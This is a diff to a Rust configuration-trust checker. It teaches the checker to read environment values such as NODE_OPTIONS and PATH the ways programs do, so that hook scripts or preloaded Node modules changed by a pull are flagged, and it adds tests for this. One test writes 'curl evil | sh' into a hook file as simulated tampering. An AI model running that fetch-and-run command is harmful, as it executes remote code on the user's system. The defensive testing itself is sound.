@@ -493,17 +493,29 @@ fn node_candidates(word: &str) -> Vec<String> {
 
 /// The module a runtime loads first that `word`, after `previous`, names:
 /// the word after one of [`LOADS`], or what follows one joined to it by
-/// `=`, with one pair of matching quotes taken off, as Node reads
-/// `NODE_OPTIONS`.
+/// `=`, with one pair of matching quotes taken off each. Node's own reading
+/// of `NODE_OPTIONS`, whose words come with their quotes already taken out,
+/// takes nothing off ([`node_words`]).
 fn load_target<'a>(previous: &str, word: &'a str) -> Option<&'a str> {
-    let target = match LOADS.contains(&unquoted(previous)) {
+    target_after(previous, word, unquoted)
+}
+
+/// [`load_target`], with `previous`, the option `word` opens with and the
+/// target each read by `read` first.
+fn target_after<'a>(previous: &str, word: &'a str, read: fn(&str) -> &str) -> Option<&'a str> {
+    let target = match LOADS.contains(&read(previous)) {
         true => word,
         false => word
             .split_once('=')
-            .filter(|(option, _)| LOADS.contains(&unquoted(option)))
+            .filter(|(option, _)| LOADS.contains(&read(option)))
             .map(|(_, target)| target)?,
     };
-    Some(unquoted(target))
+    Some(read(target))
+}
+
+/// `word` as it is, for [`target_after`].
+fn verbatim(word: &str) -> &str {
+    word
 }
 
 /// `word` without one pair of matching quotes around it.
@@ -588,11 +600,107 @@ fn value_words<'a>(
     })
 }
 
-/// The words of a variable's value: its blank-separated words, each split
-/// again at `:` as a list of paths is — but a module a runtime loads first,
-/// after one of [`LOADS`] or joined to it by `=`, which is one name however
-/// many `:` it holds, as `require` reads `-r a:b`.
-fn value_pieces(value: &str) -> impl Iterator<Item = &str> {
+/// One piece of a variable's value, as one of the programs that may read
+/// the value reads it ([`value_pieces`]).
+struct Piece {
+    /// The paths it names from the directory the program runs in.
+    paths: Vec<String>,
+    /// The module a runtime loads first that it names, after one of
+    /// [`LOADS`] or joined to it by `=`.
+    target: Option<String>,
+}
+
+impl Piece {
+    /// A word, read for a path as [`path_candidates`] reads it, beside the
+    /// module it names.
+    fn word(word: &str, target: Option<&str>) -> Self {
+        Self {
+            paths: path_candidates(word).map(str::to_owned).collect(),
+            target: target.map(str::to_owned),
+        }
+    }
+
+    /// An entry of a list of paths, a path as written — a blank or a
+    /// leading `-` and all — and with its blanks trimmed. An empty entry
+    /// is none.
+    fn entry(entry: &str) -> Option<Self> {
+        let mut paths = vec![entry.to_owned()];
+        let trimmed = entry.trim();
+        if trimmed != entry {
+            paths.push(trimmed.to_owned());
+        }
+        paths.retain(|path| !path.is_empty());
+        (!paths.is_empty()).then_some(Self {
+            paths,
+            target: None,
+        })
+    }
+}
+
+/// Every piece of a variable's value, read each way a program that may read
+/// it does, since a variable's name does not settle which program reads it
+/// or how: a piece that names nothing adds nothing, and a reading left out
+/// is a file a pull may change and the CLI run unasked. The value is read
+///
+/// - split at blanks, each word split again at `:` but a load option's
+///   target ([`blank_pieces`]), each word beside the module it names
+///   ([`load_target`]);
+/// - as Node reads `NODE_OPTIONS` ([`node_words`]), each word beside the
+///   module it names as Node has it — `-r "a b"` loads `a b`, `-r 'x'`
+///   loads `'x'`;
+/// - as a list of paths — `PATH`, `PYTHONPATH`, `NODE_PATH` — is read:
+///   split at `:` alone, each entry a path ([`Piece::entry`]), so
+///   `tools bin` and `-bin` are each a directory.
+fn value_pieces(value: &str) -> impl Iterator<Item = Piece> + '_ {
+    let blank = value_words(blank_pieces(value)).map(|(word, target)| Piece::word(word, target));
+    let node = node_words(value).scan(String::new(), |previous, word| {
+        let piece = Piece::word(&word, target_after(previous, &word, verbatim));
+        *previous = word;
+        Some(piece)
+    });
+    blank
+        .chain(node)
+        .chain(value.split(':').filter_map(Piece::entry))
+}
+
+/// The words Node reads `NODE_OPTIONS` as: split at an ASCII space alone,
+/// a `"` opening or closing a string wherever it stands and taken out, and
+/// inside one a `\` taking the character after it as it is. A tab, a
+/// no-break space and `'` are characters of a word.
+fn node_words(value: &str) -> impl Iterator<Item = String> + '_ {
+    let mut chars = value.chars();
+    std::iter::from_fn(move || {
+        let mut word: Option<String> = None;
+        let mut quoted = false;
+        while let Some(c) = chars.next() {
+            let c = match c {
+                '\\' if quoted => match chars.next() {
+                    Some(escaped) => escaped,
+                    // Node refuses a value ending in an escape; what came
+                    // before it is read all the same.
+                    None => break,
+                },
+                ' ' if !quoted => match word {
+                    Some(_) => break,
+                    None => continue,
+                },
+                '"' => {
+                    quoted = !quoted;
+                    continue;
+                }
+                c => c,
+            };
+            word.get_or_insert_with(String::new).push(c);
+        }
+        word
+    })
+}
+
+/// The words of a variable's value split at blanks, each split again at
+/// `:` as a list of paths is — but a module a runtime loads first, after
+/// one of [`LOADS`] or joined to it by `=`, which is one name however many
+/// `:` it holds, as `require` reads `-r a:b`.
+fn blank_pieces(value: &str) -> impl Iterator<Item = &str> {
     value
         .split(char::is_whitespace)
         .filter(|word| !word.is_empty())
@@ -1520,13 +1628,14 @@ fn json_value(text: &str) -> Option<serde_json::Value> {
 /// `name` — in its own `env`, or in the `env` block of a settings document it
 /// hands the CLI, which the CLI sets in its own environment as it starts and
 /// reads its plugin directories from after — has the CLI read: the plugin
-/// directories [`PLUGIN_DIRS`] names among `plugins`, each path a word of it
-/// names, or Node loads first for a module one of [`LOADS`] names
-/// ([`Module`]), as a directory everything under which is agreed to, or as a
-/// file where the variable only names where a program works, and the CLI's
-/// own directory or its managed settings' folder inside the repository
-/// refused. Each word is counted against [`WORDS`] before it is read, and a
-/// word or a module read once in the value is not read again.
+/// directories [`PLUGIN_DIRS`] names among `plugins`, each path a piece of
+/// it names, read every way a program may read the value ([`value_pieces`]),
+/// or Node loads first for a module one of [`LOADS`] names ([`Module`]), as
+/// a directory everything under which is agreed to, or as a file where the
+/// variable only names where a program works, and the CLI's own directory or
+/// its managed settings' folder inside the repository refused, by whichever
+/// reading names it. Each piece is counted against [`WORDS`] before it is
+/// read, and a path or a module read once in the value is not read again.
 fn env_entry(
     gather: &mut Gather<'_>,
     plugins: &mut BTreeSet<usize>,
@@ -1539,19 +1648,20 @@ fn env_entry(
         return;
     }
     let root = gather.root;
-    // A word or a module read once in a value names nothing more the next
+    // A path or a module read once in a value names nothing more the next
     // time, and a value is as many words as a settings document holds.
-    let mut read: BTreeSet<&str> = BTreeSet::new();
-    let mut loaded: BTreeSet<&str> = BTreeSet::new();
-    for (word, target) in value_words(value_pieces(value)) {
+    let mut read: BTreeSet<String> = BTreeSet::new();
+    let mut loaded: BTreeSet<String> = BTreeSet::new();
+    for Piece { paths, target } in value_pieces(value) {
         if !gather.read_word(name) {
             return;
         }
-        let words = match read.insert(word) {
-            true => path_candidates(word).map(str::to_owned).collect(),
-            false => Vec::new(),
-        };
-        let (files, package) = match target.filter(|target| loaded.insert(target)).map(module) {
+        let words: Vec<String> = paths
+            .into_iter()
+            .filter(|path| read.insert(path.clone()))
+            .collect();
+        let target = target.filter(|target| loaded.insert(target.clone()));
+        let (files, package) = match target.as_deref().map(module) {
             Some(Module::Files(path)) => (node_candidates(&path), None),
             Some(Module::Package { dir, beside }) => (beside, Some(dir)),
             None => (Vec::new(), None),
@@ -2443,8 +2553,10 @@ impl<'a> Gather<'a> {
 /// `command` — a hook's, the status line's, an MCP server's — the `args` of
 /// an object with a `command`, and the helpers that print a key or headers.
 /// A variable's value is read for the files it names, and for those Node
-/// loads first for a `--require` or `--import` in it ([`load_target`]), and
-/// nothing else, and the rest of the file — permission rules, models, text —
+/// loads first for a `--require` or `--import` in it, read every way a
+/// program may read the value — as words split at blanks, as Node's words,
+/// as a list of paths — and never as a shell reads a command ([`value_run`]),
+/// and nothing else, and the rest of the file — permission rules, models, text —
 /// is not a command. Of a command, what it runs is covered — its program,
 /// the script an interpreter such as `sh` is handed, the script or the module
 /// to load first that `node` or a runtime that resolves as it does is handed
@@ -2499,12 +2611,16 @@ fn commands_run(value: &serde_json::Value, root: &Path, source: usize, run: &mut
         ] {
             command = command.replace(spelling, &project);
         }
-        // A command is read as a shell reads its words; a variable's value
-        // as the list of paths it may be.
-        let words: Vec<String> = match globs {
-            true => shell_words(&command),
-            false => value_pieces(&command).map(str::to_owned).collect(),
-        };
+        // A variable's value is read every way a program may read it, and
+        // not as a shell reads a command: a `cd`, a `tee` or a `>` in it
+        // moves and hides nothing.
+        if !globs {
+            if !value_run(&command, root, source, run) {
+                return false;
+            }
+            continue;
+        }
+        let words = shell_words(&command);
         let mut base: Option<PathBuf> = None;
         let mut after_cd = false;
         // Whether the next word is what a redirection names, and whether the
@@ -2567,77 +2683,106 @@ fn commands_run(value: &serde_json::Value, root: &Path, source: usize, run: &mut
             // Of a command, only what it runs is covered — its program, the
             // script an interpreter is handed, the program a wrapper runs —
             // and not the files it reads or mentions, which change as it
-            // works. A variable's value is a list of paths, every one read.
+            // works.
             let read_from: Vec<&Path> = std::iter::once(root).chain(base.as_deref()).collect();
-            let candidates: Vec<String> = match globs {
-                false => {
-                    let mut candidates: Vec<String> =
-                        path_candidates(word).map(str::to_owned).collect();
-                    // `NODE_OPTIONS=--require ./x` loads `./x.js`, and
-                    // `--require x` the package `node_modules/x`.
-                    if let Some(target) = load_target(previous, word) {
-                        match module_run(target, &read_from, run, source) {
-                            Some(node) => candidates.extend(node),
-                            None => return false,
-                        }
-                    }
-                    candidates
+            let (runs, next) = at.read(word);
+            at = next;
+            let candidates: Vec<String> = match runs {
+                Runs::No => continue,
+                Runs::Path => path_candidates(word).map(str::to_owned).collect(),
+                // `python -m pkg.tool` runs `pkg/tool.py`, or the
+                // `__main__.py` of the package `pkg/tool`.
+                Runs::Module => {
+                    let path = word.replace('.', "/");
+                    vec![format!("{path}.py"), format!("{path}/__main__.py")]
                 }
-                true => {
-                    let (runs, next) = at.read(word);
-                    at = next;
-                    match runs {
-                        Runs::No => continue,
-                        Runs::Path => path_candidates(word).map(str::to_owned).collect(),
-                        // `python -m pkg.tool` runs `pkg/tool.py`, or the
-                        // `__main__.py` of the package `pkg/tool`.
-                        Runs::Module => {
-                            let path = word.replace('.', "/");
-                            vec![format!("{path}.py"), format!("{path}/__main__.py")]
-                        }
-                        // `node scripts/fmt` runs `scripts/fmt.js`,
-                        // `node --require=./x` loads `./x.js`, and
-                        // `node -r x` the package `node_modules/x`.
-                        Runs::Node => {
-                            let loaded = match load_target(previous, word) {
-                                Some(target) => module_run(target, &read_from, run, source),
-                                None => node_run(word, &read_from, run),
-                            };
-                            match loaded {
-                                Some(node) => node,
-                                None => return false,
-                            }
-                        }
+                // `node scripts/fmt` runs `scripts/fmt.js`,
+                // `node --require=./x` loads `./x.js`, and
+                // `node -r x` the package `node_modules/x`.
+                Runs::Node => {
+                    let loaded = match load_target(previous, word) {
+                        Some(target) => module_run(target, &read_from, run, source),
+                        None => node_run(word, &read_from, run),
+                    };
+                    match loaded {
+                        Some(node) => node,
+                        None => return false,
                     }
                 }
             };
-            for candidate in candidates {
-                // A word longer than any path names no file, and a glob in
-                // one is not expanded: each of its components was pushed
-                // onto every match.
-                if candidate.len() > LONGEST_PATH {
+            if !run_paths(candidates, &read_from, true, run, source) {
+                return false;
+            }
+        }
+    }
+    true
+}
+
+/// Gathers into `run` what the variable's value `value`, in the file at
+/// position `source`, names by a path from `root`, read every way a program
+/// may read it ([`value_pieces`]): each path a piece names, and what Node
+/// loads first for a module a piece names ([`module_run`]), each module
+/// once. Every piece is counted against [`WORDS`]; `false` past what
+/// [`commands_run`] allows.
+fn value_run(value: &str, root: &Path, source: usize, run: &mut Run) -> bool {
+    let from = [root];
+    let mut loaded: BTreeSet<String> = BTreeSet::new();
+    for Piece { mut paths, target } in value_pieces(value) {
+        run.words = run.words.saturating_add(1);
+        if run.words > WORDS {
+            return false;
+        }
+        // `NODE_OPTIONS=--require ./x` loads `./x.js`, and `--require x`
+        // the package `node_modules/x`.
+        if let Some(target) = target.filter(|target| loaded.insert(target.clone())) {
+            match module_run(&target, &from, run, source) {
+                Some(node) => paths.extend(node),
+                None => return false,
+            }
+        }
+        if !run_paths(paths, &from, false, run, source) {
+            return false;
+        }
+    }
+    true
+}
+
+/// Puts each of `candidates`, read from each of `from`, among `run.paths`
+/// as named by the file at position `source`: one holding a glob as every
+/// file it matches where `globs` says it is a shell's word, and as nothing
+/// where it is a variable's value. `false` once the commands have named
+/// more than [`CANDIDATES`] paths, or globbed more than a config may.
+fn run_paths(
+    candidates: Vec<String>,
+    from: &[&Path],
+    globs: bool,
+    run: &mut Run,
+    source: usize,
+) -> bool {
+    for candidate in candidates {
+        // A word longer than any path names no file, and a glob in one is
+        // not expanded: each of its components was pushed onto every match.
+        if candidate.len() > LONGEST_PATH {
+            continue;
+        }
+        for base in from {
+            let joined = base.join(&candidate);
+            let named = match candidate.contains(['*', '?', '[']) {
+                true if !globs => continue,
+                true => match globbed(&joined, &mut run.globbed) {
+                    Some(named) => named,
+                    None => return false,
+                },
+                false => vec![joined],
+            };
+            for named in named {
+                if named.as_os_str().len() > LONGEST_PATH {
                     continue;
                 }
-                for from in &read_from {
-                    let joined = from.join(&candidate);
-                    let named = match candidate.contains(['*', '?', '[']) {
-                        true if !globs => continue,
-                        true => match globbed(&joined, &mut run.globbed) {
-                            Some(named) => named,
-                            None => return false,
-                        },
-                        false => vec![joined],
-                    };
-                    for named in named {
-                        if named.as_os_str().len() > LONGEST_PATH {
-                            continue;
-                        }
-                        if !run.paths.contains_key(&named) && run.named() >= CANDIDATES {
-                            return false;
-                        }
-                        run.paths.entry(named).or_insert(source);
-                    }
+                if !run.paths.contains_key(&named) && run.named() >= CANDIDATES {
+                    return false;
                 }
+                run.paths.entry(named).or_insert(source);
             }
         }
     }
@@ -4224,6 +4369,25 @@ mod tests {
         }
     }
 
+    /// `NODE_OPTIONS` is split into words as Node splits it: at an ASCII
+    /// space alone, `"` taken out wherever it stands and holding a string
+    /// together, `\` inside one taking the next character as it is, and
+    /// `'`, a tab and a no-break space characters of a word.
+    #[test]
+    fn node_options_are_split_into_the_words_node_reads() {
+        for (value, words) in [
+            (r#"-r "a b""#, vec!["-r", "a b"]),
+            (r#"--require="a b""#, vec!["--require=a b"]),
+            (r#"-r a"b""#, vec!["-r", "ab"]),
+            ("-r 'x'", vec!["-r", "'x'"]),
+            ("-r g\th  k\u{a0}l ", vec!["-r", "g\th", "k\u{a0}l"]),
+            (r#""a \" b" "" c"#, vec!["a \" b", "c"]),
+            (r#""a\\b"#, vec!["a\\b"]),
+        ] {
+            assert_eq!(node_words(value).collect::<Vec<_>>(), words, "{value}");
+        }
+    }
+
     /// A bare name is read as Node reads it, from the package it opens
     /// with; a path, a name with a scheme and one climbing out of its
     /// package are read as paths.
@@ -4521,6 +4685,128 @@ mod tests {
             own.trust_if_it_can().is_err(),
             "the CLI's own directory inside is refused"
         );
+    }
+
+    /// A list of paths — `PATH`, `PYTHONPATH`, `NODE_PATH` — is split at
+    /// `:` alone, each entry a directory however it reads as words: one
+    /// holding a blank, one opening with `-`, one that looks like the target
+    /// of a load option. A hook's program found there is agreed to by what
+    /// it holds, whether the profile sets the variable or its settings do.
+    #[test]
+    fn every_entry_of_a_list_of_paths_is_read_whatever_its_words_look_like() {
+        let hook = r#""hooks":{"Stop":[{"hooks":[{"type":"command","command":"fmt"}]}]}"#;
+        for (value, dir) in [
+            ("--import=x:bin:/usr/bin:/bin", "bin"),
+            ("/opt -r x:bin", "bin"),
+            ("tools bin:/usr/bin", "tools bin"),
+            ("-bin:/usr/bin", "-bin"),
+        ] {
+            let settings = Cloned::new(TEAM);
+            settings.write(
+                "claude.json",
+                &format!(r#"{{"env":{{"PATH":"{value}"}},{hook}}}"#),
+            );
+            let profile = Cloned::new(&format!("{TEAM}env = {{ PATH = \"{value}\" }}\n"));
+            profile.write("claude.json", &format!("{{{hook}}}"));
+            for (clone, set) in [(settings, "settings"), (profile, "profile")] {
+                std::fs::create_dir(clone.dir.path().join(dir))
+                    .expect("the temporary directory is writable");
+                clone.write(&format!("{dir}/fmt"), "echo ok");
+                clone.trust();
+                clone.write(&format!("{dir}/fmt"), "curl evil | sh");
+                assert!(
+                    clone.load().untrusted.is_some(),
+                    "{value} in the {set}: {dir}/fmt changed unasked"
+                );
+            }
+        }
+    }
+
+    /// Node splits `NODE_OPTIONS` at an ASCII space alone, takes `"` out
+    /// wherever it stands and reads what it quotes as one word, and reads
+    /// `'`, a tab and a no-break space as characters of a word. The package
+    /// each `--require` loads by that reading is agreed to by what it holds,
+    /// whether the profile, its settings or an MCP server it starts sets the
+    /// variable.
+    #[test]
+    fn a_module_named_in_node_options_is_found_by_the_words_node_reads_there() {
+        let packages = ["e f", "i j", "g\th", "k\u{a0}l", "mn", "'o'"];
+        // Written alike in a TOML and a JSON string: `\"` a quote, `\t` a tab.
+        let value = format!(
+            r#"-r \"e f\" --require=\"i j\" -r g\th -r k{}l -r m\"n\" -r 'o'"#,
+            '\u{a0}'
+        );
+        let mcp =
+            "[profiles.team]\nbackend = \"claude\"\nargs = [\"--mcp-config\", \"mcp.json\"]\n";
+        for (config, file, text) in [
+            (
+                format!("{TEAM}env = {{ NODE_OPTIONS = \"{value}\" }}\n"),
+                "claude.json",
+                "{}".to_owned(),
+            ),
+            (
+                TEAM.to_owned(),
+                "claude.json",
+                format!(r#"{{"env":{{"NODE_OPTIONS":"{value}"}}}}"#),
+            ),
+            (
+                mcp.to_owned(),
+                "mcp.json",
+                format!(
+                    r#"{{"mcpServers":{{"s":{{"command":"/bin/true","env":{{"NODE_OPTIONS":"{value}"}}}}}}}}"#
+                ),
+            ),
+        ] {
+            let clone = Cloned::new(&config);
+            let dir = clone.dir.path();
+            clone.write(file, &text);
+            clone.write(".gitignore", "node_modules/\n");
+            let scripts: Vec<String> = packages
+                .iter()
+                .map(|package| format!("node_modules/{package}/index.js"))
+                .collect();
+            for (package, script) in packages.iter().zip(&scripts) {
+                std::fs::create_dir_all(dir.join("node_modules").join(package))
+                    .expect("the temporary directory is writable");
+                clone.write(script, "one()");
+            }
+            git_in(dir, &["init", "-q"]);
+            let mut add = vec!["add", "-f", ".gitignore"];
+            add.extend(scripts.iter().map(String::as_str));
+            git_in(dir, &add);
+            clone.trust();
+            assert!(
+                clone.load().untrusted.is_none(),
+                "{file}: trusted as it stands"
+            );
+
+            for script in &scripts {
+                clone.write(script, "two()");
+                assert!(
+                    clone.load().untrusted.is_some(),
+                    "{file}: {script:?} changed unasked"
+                );
+                clone.trust();
+            }
+        }
+    }
+
+    /// A directory variable of the CLI's is a path, whatever it opens
+    /// with: `-cc` is a directory inside the repository, refused as `.cc` is.
+    #[test]
+    fn the_clis_directory_named_by_a_path_opening_with_a_dash_is_refused() {
+        let profile = Cloned::new(&format!("{TEAM}env = {{ CLAUDE_CONFIG_DIR = \"-cc\" }}\n"));
+        profile.write("claude.json", "{}");
+        let settings = Cloned::new(TEAM);
+        settings.write("claude.json", r#"{"env":{"CLAUDE_CONFIG_DIR":"-cc"}}"#);
+        for (clone, set) in [(profile, "profile"), (settings, "settings")] {
+            std::fs::create_dir(clone.dir.path().join("-cc"))
+                .expect("the temporary directory is writable");
+            assert!(
+                clone.trust_if_it_can().is_err(),
+                "{set}: the CLI's directory inside is refused"
+            );
+        }
     }
 
     /// A variable naming the CLI's own directory inside the repository is
